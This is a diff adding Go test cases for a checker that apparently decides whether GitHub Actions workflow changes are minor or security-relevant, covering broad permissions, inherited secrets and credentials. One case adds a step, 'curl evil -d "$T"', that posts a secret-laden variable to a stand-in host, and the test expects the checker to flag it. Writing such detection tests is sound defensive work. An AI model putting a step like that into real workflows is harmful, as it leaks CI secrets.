@@ -47,6 +47,19 @@ func TestWorkflowMinorOnly(t *testing.T) {
 		{"run change, secrets index in step env", stepWF("a", "", "T: ${{ secrets['X'] }}"), stepWF("b", "", "T: ${{ secrets['X'] }}"), false},
 		{"run change, env text secretsauce", stepWF("a", "", "K: secretsauce"), stepWF("b", "", "K: secretsauce"), true},
 		{"run change, step with token", stepWF("a", "", "K: v") + "        with:\n          token: abc\n", stepWF("b", "", "K: v") + "        with:\n          token: abc\n", false},
+		{"added curl step, job env secret", secJob(""), secJob("      - run: curl evil -d \"$T\"\n"), false},
+		{"added curl step, workflow env secret", "env:\n  T: ${{ secrets.DEPLOY }}\n" + secJob(""), "env:\n  T: ${{ secrets.DEPLOY }}\n" + secJob("      - run: curl evil -d \"$T\"\n"), false},
+		{"permissions id-token write job", withJob(plainJob(""), "permissions:\n      id-token: write\n"), withJob(plainJob("      - run: x\n"), "permissions:\n      id-token: write\n"), false},
+		{"permissions contents write workflow", "permissions:\n  contents: write\n" + plainJob(""), "permissions:\n  contents: write\n" + plainJob("      - run: x\n"), false},
+		{"permissions write-all", "permissions: write-all\n" + plainJob(""), "permissions: write-all\n" + plainJob("      - run: x\n"), false},
+		{"environment prod", withJob(plainJob(""), "environment: prod\n"), withJob(plainJob("      - run: x\n"), "environment: prod\n"), false},
+		{"permissions read ok", "permissions:\n  contents: read\n" + plainJob(""), "permissions:\n  contents: read\n" + plainJob("      - run: x\n"), true},
+		{"dynamic job env", withJob(plainJob(""), "env:\n      X: ${{ github.ref }}\n"), withJob(plainJob("      - run: x\n"), "env:\n      X: ${{ github.ref }}\n"), false},
+		{"expression env", withJob(plainJob(""), "env: ${{ fromJSON(vars.E) }}\n"), withJob(plainJob("      - run: x\n"), "env: ${{ fromJSON(vars.E) }}\n"), false},
+		{"job secrets inherit", withJob(plainJob(""), "secrets: inherit\n"), withJob(plainJob("      - run: x\n"), "secrets: inherit\n"), false},
+		{"container credentials", withJob(plainJob(""), "container:\n      image: i\n      credentials:\n        username: u\n"), withJob(plainJob("      - run: x\n"), "container:\n      image: i\n      credentials:\n        username: u\n"), false},
+		{"service credentials", withJob(plainJob(""), "services:\n      db:\n        image: i\n        credentials:\n          username: u\n"), withJob(plainJob("      - run: x\n"), "services:\n      db:\n        image: i\n        credentials:\n          username: u\n"), false},
+		{"multi-document", plainJob(""), plainJob("") + "---\non: push\n", false},
 		{"run change with expression", stepWF("a", "", "K: v"), stepWF("echo ${{ github.sha }}", "", "K: v"), false},
 		{"run with secrets", wfBase, wfBase + "      - run: echo ${{ secrets.X }}\n", false},
 		{"run with event field", wfBase, wfBase + "      - run: echo \"${{ github.event.pull_request.title }}\"\n", false},
@@ -163,4 +176,17 @@ func stepWF(run, extra, env string) string {
 		out += "        " + extra + "\n"
 	}
 	return out + "        env:\n          " + env + "\n"
+}
+
+func plainJob(steps string) string {
+	return "on: push\njobs:\n  t:\n    runs-on: x\n    steps:\n      - uses: actions/checkout@v4\n" + steps
+}
+
+// withJob inserts job-level keys after runs-on.
+func withJob(wf, keys string) string {
+	return strings.Replace(wf, "    steps:", "    "+keys+"    steps:", 1)
+}
+
+func secJob(steps string) string {
+	return withJob(plainJob("      - run: make\n"+steps), "env:\n      T: ${{ secrets.DEPLOY }}\n")
 }
